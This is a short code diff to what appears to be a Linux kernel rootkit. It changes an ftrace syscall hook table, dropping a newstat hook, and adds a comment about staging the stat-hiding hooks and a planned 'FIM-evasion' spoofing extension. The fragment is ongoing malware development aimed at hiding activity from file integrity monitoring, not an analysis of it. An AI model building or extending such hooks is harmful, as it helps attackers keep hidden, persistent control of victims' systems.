@@ -157,7 +157,13 @@ out:
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_read",    hook_read,    &orig_read),
-    HOOK("__x64_sys_newstat", hook_newstat, &orig_newstat),
+    /* NOTE: __x64_sys_newstat intentionally omitted here.
+     * hiding_stat.c registers IPMODIFY on __x64_sys_newstat (stage 7).
+     * Linux 5.0+ only allows ONE IPMODIFY ops per function; a second
+     * registration returns -EBUSY and prevents module load.
+     * boot_camouflage's hook_newstat is a pass-through skeleton
+     * (future FIM-evasion extension); integrate with hiding_stat's
+     * hook when real spoofing logic is added. */
 };
 #else
 /* <4.17: kprobe backend not yet converted for this module. */
